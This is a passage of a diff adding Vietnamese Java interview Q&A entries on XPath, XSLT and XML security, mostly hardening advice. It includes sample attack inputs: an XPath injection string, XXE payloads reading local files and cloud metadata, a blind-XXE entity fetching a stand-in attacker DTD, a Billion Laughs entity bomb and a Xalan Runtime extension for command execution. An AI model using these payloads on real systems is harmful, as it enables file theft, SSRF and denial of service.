+          - **Biên dịch trước với `XPath.compile(...)`:** Khi cùng biểu thức chạy lặp trên hàng nghìn tài liệu, biên dịch sẵn `XPathExpression` giúp tránh phân tích cú pháp lại chuỗi XPath ở mỗi lần gọi.
+          - **Giới hạn bộ nhớ:** XPath chuẩn trong JDK chạy trên cây DOM (`Document`), nên phù hợp với tài liệu nhỏ/vừa đã nằm trong RAM.
+
+          **3. Ví dụ minh họa**
+          ```java
+          XPath xpath = XPathFactory.newInstance().newXPath();
+          XPathExpression expr = xpath.compile("//item[@active='true' and number(price) > 100000]/sku/text()");
+          NodeList skus = (NodeList) expr.evaluate(doc, XPathConstants.NODESET);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Thread-safety của `XPath` và `XPathExpression`:** Theo đặc tả JAXP, cả `XPath` lẫn `XPathExpression` đều **không thread-safe** — không chia sẻ một instance `XPathExpression` dùng chung cho nhiều request song song (dùng `ThreadLocal` hoặc tạo mới từ `XPathFactory`).
+          - **Tránh lạm dụng `//` trên cây DOM lớn:** Trục `//` quét toàn bộ cây con ở mọi tầng; nếu biết cấu trúc cố định, viết đường dẫn cụ thể `/orders/order/items/item` sẽ nhanh hơn đáng kể.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Khi truy vấn XPath trên tài liệu có namespace mặc định, bạn sẽ cấu hình ánh xạ prefix trong bộ đánh giá thế nào?"
+        knowledge: "Quy tắc xử lý namespace trong XPath 1.0 (chuẩn JDK): tên phần tử không tiền tố trong biểu thức XPath luôn khớp nút không có namespace, nên không khớp được với phần tử thuộc namespace mặc định; bắt buộc phải cài đặt `NamespaceContext` ánh xạ một tiền tố giả lập (như `ns`) tới URI của namespace mặc định và viết truy vấn dạng `//ns:Tag`."
+        answer: |
+          **1. Trả lời trực diện**
+          Trong **XPath 1.0** (chuẩn của JDK), tên thẻ không có prefix (như `//Order`) **luôn chỉ khớp các thẻ không có namespace**, nên sẽ trả về rỗng trên XML có `xmlns="..."`. Ta bắt buộc phải cài đặt **`NamespaceContext`** ánh xạ một prefix giả lập (ví dụ `ord`) tới URI của namespace mặc định rồi truy vấn dạng `//ord:Order`.
+
+          **2. Cơ chế hoạt động của `NamespaceContext` trong XPath**
+          - **Bật `setNamespaceAware(true)` cho DOM trước:** Nếu `DocumentBuilderFactory` quên bật `namespaceAware`, cây DOM sẽ không có thông tin namespace và mọi XPath có prefix đều thất bại!
+          - **Cài đặt `NamespaceContext.getNamespaceURI(prefix)`:** Ánh xạ bất kỳ prefix nào bạn đặt trong biểu thức XPath (không cần trùng với prefix trong file XML gốc — chỉ cần khớp URI).
+          - **Lưu ý 2 phương thức còn lại (`getPrefix`, `getPrefixes`):** Thường chỉ cần trả `null` khi đánh giá XPath chiều đọc.
+
+          **3. Ví dụ minh họa**
+          ```java
+          xpath.setNamespaceContext(new NamespaceContext() {
+              public String getNamespaceURI(String prefix) {
+                  return "ord".equals(prefix) ? "urn:corp:order:v1" : XMLConstants.NULL_NS_URI;
+              }
+              public String getPrefix(String uri) { return null; }
+              public Iterator<String> getPrefixes(String uri) { return null; }
+          });
+          NodeList list = (NodeList) xpath.evaluate("//ord:Order/ord:Amount", doc, XPathConstants.NODESET);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Lỗi kinh điển nhất khi làm việc với XPath + XML có `xmlns`:** Quên `NamespaceContext` hoặc quên `dbf.setNamespaceAware(true)` -> biểu thức chạy không báo lỗi exception nào mà âm thầm trả về `NodeList` rỗng `length = 0`!
+          - **Mẹo chống quên thuộc tính:** Thuộc tính không tiền tố trên XML (như `id="10"`) vẫn truy vấn là `@id` (không gắn `ord:@id`) vì thuộc tính không thừa hưởng namespace mặc định.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ phân biệt kết quả XPath trả về nút, danh sách nút, chuỗi và số khi tích hợp Java như thế nào?"
+        knowledge: "Các hằng kiểu trả về của `XPathConstants` khi gọi `evaluate(expr, doc, returnType)`: phân biệt `NODE` (nút đơn đầu tiên hoặc `null`), `NODESET` (`NodeList` tập nút), `STRING`, `NUMBER` (`Double`) và `BOOLEAN` để tránh lỗi ép kiểu hoặc bỏ sót phần tử khi biểu thức khớp nhiều kết quả."
+        answer: |
+          **1. Trả lời trực diện**
+          Khi gọi `xpath.evaluate(expr, doc, returnType)` trong Java, ta chỉ định kiểu kết quả tường minh qua các hằng **`XPathConstants`**: `NODE` (một `Node` đầu tiên), `NODESET` (`NodeList`), `STRING`, `NUMBER` (`Double`) hoặc `BOOLEAN` để tránh lỗi ép kiểu và bỏ sót phần tử khớp.
+
+          **2. Bảng phân biệt các hằng `XPathConstants`**
+          | Hằng `XPathConstants` | Kiểu Java trả về | Hành vi khi không khớp / Khớp nhiều |
+          | :--- | :--- | :--- |
+          | **`NODE`** | `org.w3c.dom.Node` | Trả về `null` nếu không khớp; chỉ lấy **nút đầu tiên** nếu khớp nhiều |
+          | **`NODESET`** | `org.w3c.dom.NodeList` | `getLength() == 0` nếu không khớp; giữ đủ toàn bộ nút khớp |
+          | **`STRING`** *(mặc định)* | `String` | Trả về chuỗi rỗng `""` nếu không khớp (hoặc text của nút đầu tiên nếu khớp nhiều) |
+          | **`NUMBER`** | `java.lang.Double` | `Double.NaN` nếu giá trị không phải số (hợp với `count(...)`, `sum(...)`) |
+          | **`BOOLEAN`** | `java.lang.Boolean` | `true` / `false` (hữu ích với kiểm tra tồn tại nút `boolean(//ord:Error)`) |
+
+          **3. Ví dụ minh họa**
+          ```java
+          Double count = (Double) xpath.evaluate("count(//ord:Item)", doc, XPathConstants.NUMBER);
+          Node firstItem = (Node) xpath.evaluate("//ord:Item[1]", doc, XPathConstants.NODE);
+          boolean hasError = (Boolean) xpath.evaluate("boolean(//ord:Error)", doc, XPathConstants.BOOLEAN);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy dùng `NODE` hoặc `STRING` khi thực chất có nhiều phần tử khớp:** Nếu biểu thức `//item/sku` khớp 5 phần tử mà bạn truyền `XPathConstants.STRING`, nó âm thầm trả mỗi phần tử đầu tiên mà không báo lỗi — hãy dùng `NODESET` bất cứ khi nào có thể có `>= 2` phần tử.
+          - **Bẫy `XPathConstants.NUMBER` ra `NaN`:** Khi hàm `sum(//item/price)` gặp một thẻ `<price>` chứa chữ hoặc rỗng, kết quả trả về `Double.NaN` — luôn kiểm tra `!Double.isNaN(val)` và không dùng `Double` đó tính tiền trực tiếp (dùng `BigDecimal` từ `STRING`).
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Khi người dùng cung cấp điều kiện tìm kiếm, bạn sẽ tránh ghép trực tiếp biểu thức XPath thiếu kiểm soát như thế nào?"
+        knowledge: "Phòng chống lỗ hổng XPath Injection khi có đầu vào người dùng: tuyệt đối không nối chuỗi trực tiếp vào biểu thức XPath; sử dụng cơ chế ràng buộc biến (`XPathVariableResolver`) với tham số `$var` trong biểu thức đã biên dịch hoặc áp whitelist chặt chẽ giá trị/cấu trúc hợp lệ."
+        answer: |
+          **1. Trả lời trực diện**
+          Để chống lỗ hổng **XPath Injection**, tuyệt đối không nối chuỗi đầu vào người dùng vào biểu thức XPath; thay vào đó ta dùng **tham số biến `$var` kết hợp `XPathVariableResolver`** (tương tự `PreparedStatement` trong SQL) hoặc kiểm tra **whitelist** nghiêm ngặt.
+
+          **2. Cơ chế lỗ hổng XPath Injection & cách chặn đứng**
+          - **Rủi ro nối chuỗi:** Nếu viết `"//user[username='" + user + "' and password='" + pass + "']"`, kẻ tấn công nhập `user = "' or '1'='1"` sẽ biến biểu thức thành luôn đúng và vượt qua xác thực hoặc trích xuất toàn bộ cây XML nhạy cảm!
+          - **Giải pháp chuẩn (`XPathVariableResolver`):** Đặt biến `$username` ngay trong biểu thức XPath tĩnh đã biên dịch sẵn; bộ giải biến trả về giá trị thô kiểu `String` nên parser chỉ so sánh giá trị văn bản thuần túy, không thể thay đổi cấu trúc biểu thức XPath.
+
+          **3. Ví dụ minh họa**
+          ```java
+          Map<String, String> vars = Map.of("targetSku", untrustedUserInput);
+          xpath.setXPathVariableResolver(qName -> vars.get(qName.getLocalPart()));
+          // An toàn tuyệt đối trước input "' or '1'='1"
+          NodeList found = (NodeList) xpath.evaluate("//ord:Item[ord:Sku = $targetSku]", doc, XPathConstants.NODESET);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Biến `$var` chỉ thay thế được giá trị, không thay thế tên thẻ/trục:** Giống như `?` trong SQL không thay được tên bảng, nếu cho phép chọn trường tìm kiếm động, phải ánh xạ qua `Map` whitelist các tên thẻ hợp lệ.
+          - **Bẫy dùng chung `XPathVariableResolver` đa luồng:** Nếu gắn `XPathVariableResolver` chứa dữ liệu request lên một `XPath` dùng chung sẽ gây rò rỉ dữ liệu chéo giữa các user — luôn tạo/gắn resolver theo phạm vi từng request hoặc dùng `ThreadLocal`.
+        readmeRelated:
+          anchorList: []
+  - groupID: 8
+    groupName: "Biến đổi tài liệu XML với XSLT"
+    questions:
+      - index: 0
+        question: "Bạn sẽ sử dụng XSLT để biến đổi một cấu trúc XML sang cấu trúc khác trong tình huống tích hợp dữ liệu nào?"
+        knowledge: "Vai trò của XSLT (`javax.xml.transform.Transformer`) trong tích hợp hệ thống: phù hợp khi cần chuyển đổi khai báo giữa hai chuẩn thông điệp XML khác schema (đổi tên thẻ, đổi namespace, tái cấu trúc lồng ghép, lọc/gom nhóm nút hoặc xuất báo cáo HTML/text từ XML) mà không phải viết lại bộ chuyển đổi thủ công mỗi lần đổi mẫu."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta dùng **XSLT (`javax.xml.transform.Transformer`)** khi cần **ánh xạ khai báo giữa hai cấu trúc XML khác nhau hoàn toàn** (ví dụ chuyển thông điệp đơn hàng nội bộ sang chuẩn XML hóa đơn điện tử/EDI của đối tác hoặc kết xuất XML sang HTML/text) mà không muốn viết code Java duyệt DOM chằng chịt.
+
+          **2. Các tình huống tích hợp phù hợp cho XSLT**
+          - **Chuyển đổi giữa hai chuẩn XML đối tác:** Đổi tên thẻ, đổi cấu trúc lồng phẳng $\leftrightarrow$ phân cấp, ánh xạ mã trạng thái hoặc đổi `namespace URI` giữa hệ thống nguồn và đích.
+          - **Tạo tài liệu hiển thị từ XML dữ liệu:** Biến đổi dữ liệu XML thành trang HTML xem trước hoặc thông điệp văn bản theo mẫu quy định.
+          - **Tách cấu hình chuyển đổi theo từng đối tác:** Khi tích hợp với 10 đối tác có 10 biến thể XML khác nhau, mỗi đối tác chỉ cần 1 tệp `.xsl` riêng mà không phải sửa code Java lõi khi một đối tác đổi tên thẻ.
+
+          **3. Ví dụ minh họa**
+          ```java
+          // Biên dịch XSL thành Templates 1 lần (thread-safe, cache được) -> tạo Transformer cho từng request
+          Templates templates = transformerFactory.newTemplates(new StreamSource(xsltStream));
+          Transformer transformer = templates.newTransformer();
+          transformer.transform(new StreamSource(inputXml), new StreamResult(outputXml));
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Cache `Templates` thay vì `Transformer`:** `Templates` (đã biên dịch stylesheet) là **thread-safe** và dùng chung được, còn `Transformer` **không thread-safe** nên phải gọi `templates.newTransformer()` mới cho mỗi luồng xử lý.
+          - **Giới hạn kích thước tệp của XSLT chuẩn:** XSLT nạp toàn bộ cây nguồn vào bộ nhớ để khớp mẫu (`xsl:template match`), nên với tệp hàng trăm MB cần tránh XSLT 1.0/2.0 thông thường (chuyển sang StAX hoặc XSLT 3.0 streaming).
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ phân biệt phần nội dung XSLT đảm nhiệm với phần kiểm tra nghiệp vụ nên giữ trong ứng dụng Java ra sao?"
+        knowledge: "Ranh giới trách nhiệm giữa stylesheet XSLT và mã Java: giữ trong XSLT phần ánh xạ cấu trúc thuần túy, đổi định dạng thẻ/namespace và quy tắc trình bày; giữ trong Java các bước xác thực XSD, kiểm tra quy tắc nghiệp vụ phức tạp, truy xuất dữ liệu ngoài/DB và xử lý lỗi giao dịch."
+        answer: |
+          **1. Trả lời trực diện**
+          **XSLT** chỉ nên đảm nhiệm **biến đổi cấu trúc thuần túy (pure structural mapping)** — đổi tên thẻ, sắp lại phân cấp, đổi namespace, định dạng hiển thị; còn **Java** giữ trọn phần **kiểm tra XSD, quy tắc nghiệp vụ phức tạp, gọi DB/API ngoài và xử lý lỗi giao dịch**.
+
+          **2. Bảng phân chia ranh giới trách nhiệm XSLT vs Java**
+          | Trách nhiệm | Đặt trong XSLT | Đặt trong Java | Lý do |
+          | :--- | :--- | :--- | :--- |
+          | Đổi tên thẻ, gom/tách cấu trúc cây, đổi namespace | **Nên** | Không cần | Ngắn gọn, khai báo trực quan bằng `xsl:template` |
+          | Tính thuế lũy tiến, tỷ giá, kiểm tra tồn kho DB | **Không** | **Bắt buộc** | Khó unit test, khó debug trong XSLT; XSLT không nên gọi DB |
+          | Xác thực XSD đầu vào & đầu ra, quản lý retry/audit | Không | **Bắt buộc** | Cần báo lỗi có cấu trúc và tích hợp luồng giao dịch |
+
+          **3. Ví dụ minh họa**
+          ```text
+          Pipeline chuẩn:
+            [XML nguồn] -> (Java: Check XXE + Validate XSD nguồn)
+                        -> (XSLT: Biến đổi sang cấu trúc XML đối tác)
+                        -> (Java: Validate XSD đích + Kiểm tra quy tắc tiền tệ/gửi HTTP)
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy nhồi extension function Java vào XSLT:** XSLT cho phép gọi hàm Java bên ngoài, nhưng lạm dụng sẽ làm stylesheet phụ thuộc chặt vào class Java nội bộ, mất tính độc lập và mở ra rủi ro bảo mật nếu không khóa extension!
+          - **Giữ XSLT thuần hàm (Pure & Stateless):** Truyền các giá trị động (như `timestamp` hay `rate` đã tính sẵn ở Java) vào XSLT qua `transformer.setParameter("fxRate", rate)` thay vì để XSLT tự tính hay lấy giờ hệ thống.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Khi biến đổi XML bằng XSLT, bạn sẽ kiểm thử namespace, thiếu phần tử và dữ liệu có ký tự đặc biệt như thế nào?"
+        knowledge: "Kỹ thuật kiểm thử biến đổi XSLT: xây dựng bộ test với XML nguồn có nhiều dạng tiền tố/namespace mặc định, phần tử tùy chọn bị thiếu hoặc rỗng, ký tự đặc biệt (`&`, `<`, tiếng Việt UTF-8), rồi xác thực kết quả đầu ra theo XSD đích hoặc so sánh cấu trúc XML chuẩn hóa thay vì so sánh chuỗi thô nhạy khoảng trắng."
+        answer: |
+          **1. Trả lời trực diện**
+          Ta xây dựng bộ test biến đổi XSLT theo **3 trục dữ liệu biên** (đa dạng tiền tố/default namespace, thẻ tùy chọn bị thiếu/rỗng, ký tự đặc biệt `& < >` & tiếng Việt UTF-8), rồi kiểm chứng kết quả bằng **XSD đích** và **so sánh cây XML chuẩn hóa (XMLUnit)** thay vì `String.equals`.
+
+          **2. Checklist 3 nhóm ca test bắt buộc cho XSLT**
+          - **Biến thể Namespace:** Test cả XML dùng tiền tố `ns1:`, tiền tố khác `ord:` lẫn default namespace `xmlns="..."` để đảm bảo XSLT khai báo đúng `xmlns:src="..."` trong `xsl:stylesheet` (nhớ quy tắc XPath 1.0 trong XSLT cũng không tự khớp default namespace nếu không gắn prefix!).
+          - **Thiếu phần tử & Giá trị rỗng:** Test khi thẻ tùy chọn không tồn tại hoặc `<note/>` rỗng xem XSLT có sinh thẻ đích rỗng không hợp lệ XSD (ví dụ `<taxRate></taxRate>` bị lỗi `xs:decimal`) hay biết ẩn thẻ đó đi bằng `<xsl:if test="normalize-space(taxRate) != ''">`.
+          - **Ký tự đặc biệt & UTF-8:** Dữ liệu chứa `Công ty A & B <HCM>`, tiếng Việt có dấu, kiểm tra kết quả đầu ra vẫn **well-formed** và giữ nguyên UTF-8.
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <!-- Tránh sinh thẻ rỗng sai kiểu xs:decimal khi nguồn thiếu hoặc rỗng -->
+          <xsl:if test="src:discount and normalize-space(src:discount) != ''">
+            <dst:Discount><xsl:value-of select="src:discount"/></dst:Discount>
+          </xsl:if>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy `disable-output-escaping="yes"`:** Tránh dùng thuộc tính này trong `<xsl:value-of>` vì nó tắt cơ chế escape tự động của XSLT và dễ tạo ra XML đầu ra hỏng cú pháp (non-well-formed) khi dữ liệu có `&` hoặc `<`.
+          - **Xác thực kết quả sau Transform:** Luôn nối bước `targetXsdValidator.validate(...)` ngay trong unit test của từng tệp `.xsl` để phát hiện tức thì nếu sửa XSLT làm lệch schema đích.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ cấu hình bộ xử lý XSLT để hạn chế truy cập tài nguyên bên ngoài và tránh tải nội dung không được phép ra sao?"
+        knowledge: "Rủi ro bảo mật của `TransformerFactory` khi chạy XSLT (đặc biệt nếu stylesheet hoặc XML đến từ nguồn không tin cậy, cho phép gọi `document()`, `xsl:import`/`include`, hoặc extension Java): bật `XMLConstants.FEATURE_SECURE_PROCESSING`, vô hiệu hóa truy cập giao thức ngoài (`ACCESS_EXTERNAL_DTD`, `ACCESS_EXTERNAL_STYLESHEET`) và khóa hàm mở rộng."
+        answer: |
+          **1. Trả lời trực diện**
+          `TransformerFactory` mặc định có thể cho phép XSLT gọi hàm `document('http://...')`, `xsl:import` từ mạng ngoài hoặc gọi hàm Java mở rộng (RCE nếu stylesheet không đáng tin cậy). Ta phải cứng hóa bằng **`FEATURE_SECURE_PROCESSING`**, đặt **`ACCESS_EXTERNAL_DTD = ""`** và **`ACCESS_EXTERNAL_STYLESHEET = ""`** (hoặc `URIResolver` whitelist nội bộ).
+
+          **2. Cơ chế tấn công qua XSLT & cách khóa bảo mật**
+          - **Rủi ro SSRF / Đọc tệp cục bộ:** Hàm `document('file:///etc/passwd')` hoặc `<xsl:include href="http://internal-service/..."/>` trong XSLT thực thi kết nối mạng/đọc file ngay khi transform.
+          - **Rủi ro gọi Extension Java (RCE):** Nếu stylesheet đến từ bên ngoài mà bật extension functions (`xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime"`), kẻ tấn công có thể thực thi lệnh hệ điều hành!
+          - **Cách khóa chuẩn trên `TransformerFactory`:** Bật `XMLConstants.FEATURE_SECURE_PROCESSING = true` (giúp chặn extension functions trên Xalan JDK), đặt `ACCESS_EXTERNAL_DTD = ""` và `ACCESS_EXTERNAL_STYLESHEET = ""` (hoặc cài `URIResolver` chỉ cho phép đọc file trong thư mục `classpath:/xslt/`).
+
+          **3. Ví dụ minh họa**
+          ```java
+          TransformerFactory tf = TransformerFactory.newInstance();
+          tf.setFeature(XMLConstants.FEATURE_SECURE_PROCESSING, true);
+          tf.setAttribute(XMLConstants.ACCESS_EXTERNAL_DTD, "");
+          tf.setAttribute(XMLConstants.ACCESS_EXTERNAL_STYLESHEET, "");
+          // Nếu cần xsl:import giữa các file nội bộ đáng tin cậy, gắn URIResolver chỉ nhận classpath whitelist
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Không bao giờ cho phép người dùng cuối tự tải lên `.xsl` tùy ý lên production:** XSLT là một ngôn ngữ lập trình đầy đủ; ngay cả khi chặn mạng và Java extension, một stylesheet độc hại vẫn có thể tạo vòng lặp đệ quy gây treo CPU/DoS — chỉ chạy các `.xsl` nội bộ đã qua review trên Git.
+          - **Khóa luôn parser đọc XML đầu vào cho `transform()`:** Khi truyền `StreamSource(xmlInput)` trực tiếp vào `transformer.transform(...)`, `TransformerFactory` sẽ tự tạo XML parser ngầm để đọc nguồn; nên kiểm tra parser nguồn đã tắt DTD/XXE hoặc truyền `SAXSource`/`DOMSource` được tạo từ parser đã cứng hóa XXE!
+        readmeRelated:
+          anchorList: []
+  - groupID: 9
+    groupName: "Bảo mật XML, phòng chống XXE và kiểm soát tài nguyên"
+    questions:
+      - index: 0
+        question: "Bạn sẽ giải thích lỗ hổng XXE phát sinh như thế nào khi parser xử lý external entity từ tài liệu không đáng tin cậy?"
+        knowledge: "Cơ chế phát sinh lỗ hổng XXE (XML External Entity): đặc tả XML cho phép khai báo thực thể tham chiếu tới URI bên ngoài (`<!ENTITY xxe SYSTEM \"file:///...\">`) trong phần DTD; nếu parser mặc định tự phân giải thực thể khi đọc XML từ người dùng, kẻ tấn công có thể đọc tệp cục bộ, thực hiện SSRF tới mạng nội bộ hoặc gây từ chối dịch vụ."
+        answer: |
+          **1. Trả lời trực diện**
+          Lỗ hổng **XXE (XML External Entity)** xảy ra khi parser đọc phần khai báo `<!DOCTYPE>` / `<!ENTITY>` trong XML do người dùng gửi lên và tự động phân giải các URI bên ngoài (`file:///`, `http://...`), cho phép kẻ tấn công **đọc tệp bí mật trên server, quét mạng nội bộ (SSRF)** hoặc đánh sập dịch vụ (DoS).
+
+          **2. Cơ chế tấn công XXE diễn ra qua 3 bước**
+          1. **Chèn khai báo DTD và External Entity:** Kẻ tấn công đưa vào đầu XML một thực thể tham chiếu tới tài nguyên hệ thống (`file:///etc/passwd` hoặc `http://169.254.169.254/latest/meta-data/`).
+          2. **Parser phân giải thực thể mặc định:** Khi parser gặp `&xxe;` bên trong một thẻ dữ liệu (ví dụ `<username>&xxe;</username>`), nó tự đọc file hoặc gọi HTTP URL đó và thay nội dung lấy được vào cây XML.
+          3. **Rò rỉ dữ liệu hoặc Out-of-Band (Blind XXE):** Kết quả được trả ngược lại trong response (như thông báo lỗi `"User root:x:0:0... not found"`) hoặc đẩy ra server ngoài qua parameter entity (`%xxe;`).
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <?xml version="1.0" encoding="UTF-8"?>
+          <!DOCTYPE order [
+            <!ENTITY leak SYSTEM "file:///etc/hostname">
+          ]>
+          <order><note>&leak;</note></order>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Blind XXE vẫn nguy hiểm dù ứng dụng không in XML ra response:** Kẻ tấn công dùng *parameter entity* (`<!ENTITY % dtd SYSTEM "http://attacker/evil.dtd">`) để ghép nội dung tệp nội bộ vào query string HTTP gửi ra ngoài hoặc thăm dò cổng mạng nội bộ qua thời gian phản hồi!
+          - **XXE ẩn trong định dạng khác:** Các tệp `.xlsx`, `.docx`, `.svg` thực chất đều chứa XML bên trong nên mọi luồng parse chúng cũng phải tắt XXE.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Khi nhận XML từ bên ngoài, bạn sẽ cấu hình DOM, SAX và StAX để vô hiệu hóa các tính năng phân giải thực thể hoặc tài nguyên ngoài không cần thiết ra sao?"
+        knowledge: "Nguyên tắc cứng hóa parser Java (OWASP XXE Prevention) trên cả `DocumentBuilderFactory`, `SAXParserFactory` và `XMLInputFactory`: ưu tiên vô hiệu hóa hoàn toàn DTD (`disallow-doctype-decl = true` hoặc `SUPPORT_DTD = false`), tắt `IS_SUPPORTING_EXTERNAL_ENTITIES`, tắt `external-general-entities`/`external-parameter-entities` và `load-external-dtd`, đồng thời cấu hình `ACCESS_EXTERNAL_DTD = \"\"`."
+        answer: |
+          **1. Trả lời trực diện**
+          Theo khuyến nghị **OWASP XXE Prevention**, cách an toàn nhất cho cả **DOM, SAX và StAX** khi đọc XML không tin cậy là **cấm hoàn toàn DTD** (`disallow-doctype-decl = true` hoặc `SUPPORT_DTD = false`), đồng thời tắt các cờ thực thể ngoài và đặt `ACCESS_EXTERNAL_DTD = ""`.
+
+          **2. Bảng cấu hình cứng hóa cho từng Parser Java**
+          | Parser Factory | Cấu hình cốt lõi bắt buộc |
+          | :--- | :--- |
+          | **`DocumentBuilderFactory` (DOM)** | `setFeature("http://apache.org/xml/features/disallow-doctype-decl", true)`, `setXIncludeAware(false)`, `setExpandEntityReferences(false)` |
+          | **`SAXParserFactory` (SAX)** | `setFeature("http://apache.org/xml/features/disallow-doctype-decl", true)`, tắt `external-general-entities` & `external-parameter-entities` |
+          | **`XMLInputFactory` (StAX)** | `setProperty(XMLInputFactory.SUPPORT_DTD, false)`, `setProperty(XMLInputFactory.IS_SUPPORTING_EXTERNAL_ENTITIES, false)` |
+
+          **3. Ví dụ minh họa (DOM & StAX hardened)**
+          ```java
+          DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
+          dbf.setFeature(XMLConstants.FEATURE_SECURE_PROCESSING, true);
+          dbf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+          dbf.setXIncludeAware(false);
+
+          XMLInputFactory xif = XMLInputFactory.newInstance();
+          xif.setProperty(XMLInputFactory.SUPPORT_DTD, false);
+          xif.setProperty(XMLInputFactory.IS_SUPPORTING_EXTERNAL_ENTITIES, false);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Bẫy cấu hình thiếu khi vẫn phải cho phép `<!DOCTYPE>`:** Nếu hệ thống bắt buộc nhận tài liệu có DTD cũ nên không đặt được `disallow-doctype-decl = true`, phải tắt **cả 3** feature trên Xerces: `external-general-entities = false`, `external-parameter-entities = false`, và `load-external-dtd = false` (thiếu 1 trong 3 vẫn có thể bị khai thác Blind XXE!).
+          - **Khóa luôn JAXB:** Khi gọi `Unmarshaller.unmarshal(stream)`, không truyền thẳng `InputStream`/`Reader` (vì JAXB tự tạo parser mặc định có thể chưa khóa ở bản cũ); luôn bọc dữ liệu đầu vào qua `XMLStreamReader` hoặc `SAXSource` đã cứng hóa XXE.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ đánh giá nguy cơ tấn công làm tiêu hao tài nguyên qua khai báo thực thể và áp dụng giới hạn xử lý XML như thế nào?"
+        knowledge: "Tấn công từ chối dịch vụ dạng Entity Expansion (Billion Laughs): các thực thể lồng nhau theo cấp số nhân khiến bộ nhớ và CPU bùng nổ dù tệp XML đầu vào rất nhỏ; biện pháp phòng vệ gồm cấm DTD/entity expansion, bật `FEATURE_SECURE_PROCESSING` của JAXP và cấu hình ngưỡng giới hạn mở rộng thực thể/thuộc tính của parser."
+        answer: |
+          **1. Trả lời trực diện**
+          Tấn công **Entity Expansion (Billion Laughs / XML Bomb)** dùng các thực thể lồng nhau theo cấp số nhân bên trong `<!DOCTYPE>` để từ một tệp XML chỉ vài trăm byte nở ra thành **hàng gigabyte văn bản trong RAM**, làm treo CPU và gây `OutOfMemoryError`. Phòng vệ triệt để nhất là **cấm DTD** và bật **`FEATURE_SECURE_PROCESSING`**.
+
+          **2. Cơ chế bùng nổ tài nguyên & các lớp giới hạn**
+          - **Cách XML Bomb hoạt động:** `&lol1;` chứa 10 lần `&lol;`, `&lol2;` chứa 10 lần `&lol1;`... tới tầng thứ 9 sẽ nở ra $10^9$ chuỗi (hàng GB) ngay trong quá trình parse!
+          - **Lớp 1 — Chặn từ gốc:** Đặt `disallow-doctype-decl = true` (hoặc `SUPPORT_DTD = false` trên StAX) làm parser từ chối ngay khi thấy `<!DOCTYPE>`, triệt tiêu hoàn toàn Entity Expansion.
+          - **Lớp 2 — Giới hạn xử lý của JAXP (`FEATURE_SECURE_PROCESSING`):** Khi bật cờ này, JDK tự động đặt trần mở rộng thực thể (ví dụ `jdk.xml.entityExpansionLimit = 64000`), độ sâu phần tử (`maxElementDepth`) và tổng kích thước văn bản/thuộc tính.
+
+          **3. Ví dụ minh họa**
+          ```xml
+          <!-- Chỉ ~400 byte nhưng khi parse có thể nở ra hàng GB nếu parser không tắt DTD/giới hạn mở rộng -->
+          <!DOCTYPE lolz [
+            <!ENTITY lol "lol">
+            <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+            <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">
+          ]>
+          <lolz>&lol2;</lolz>
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn**
+          - **Rủi ro từ nén (XML + ZIP Bomb):** Nếu nhận `.docx`/`.xlsx`/XML nén GZIP qua HTTP, một file GZIP 1 MB có thể giải nén thành 1 GB XML trước khi tới parser -> phải giới hạn số byte đọc ra sau giải nén (`BoundedInputStream`).
+          - **Bẫy cấu hình `SecurityManager` cũ vs thuộc tính JDK hiện đại:** Trên JDK 17+, dùng `XMLConstants.FEATURE_SECURE_PROCESSING` và các thuộc tính JAXP chuẩn (`jdk.xml.entityExpansionLimit`, `jdk.xml.maxElementDepth`) để tinh chỉnh ngưỡng chặt hơn (ví dụ giảm xuống vài nghìn thay vì 64.000).
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Khi xác thực XSD được yêu cầu, bạn sẽ hạn chế việc tải schema và các tham chiếu phụ từ địa chỉ bên ngoài ra sao?"
+        knowledge: "Kiểm soát `SchemaFactory` và `Validator` khi xác thực XML bằng XSD: chặn tài liệu tự khai báo `xsi:schemaLocation`/`noNamespaceSchemaLocation` dẫn parser tải schema từ mạng ngoài bằng cách nạp XSD nội bộ đã tin cậy, đặt `ACCESS_EXTERNAL_DTD` và `ACCESS_EXTERNAL_SCHEMA` về rỗng hoặc chỉ định `LSResourceResolver` cục bộ theo whitelist."
+        answer: |
+          **1. Trả lời trực diện**
+          Khi validate XSD cho XML từ bên ngoài, không bao giờ để `Validator` tin vào `xsi:schemaLocation` tự động tải schema từ mạng; ta phải **nạp sẵn `Schema` từ XSD nội bộ đáng tin cậy**, đặt **`ACCESS_EXTERNAL_DTD = ""`** và **`ACCESS_EXTERNAL_SCHEMA = ""`** (hoặc dùng `LSResourceResolver` chỉ cho phép file trong `classpath`).
+
+          **2. Cơ chế phòng chống SSRF qua XSD Validation**
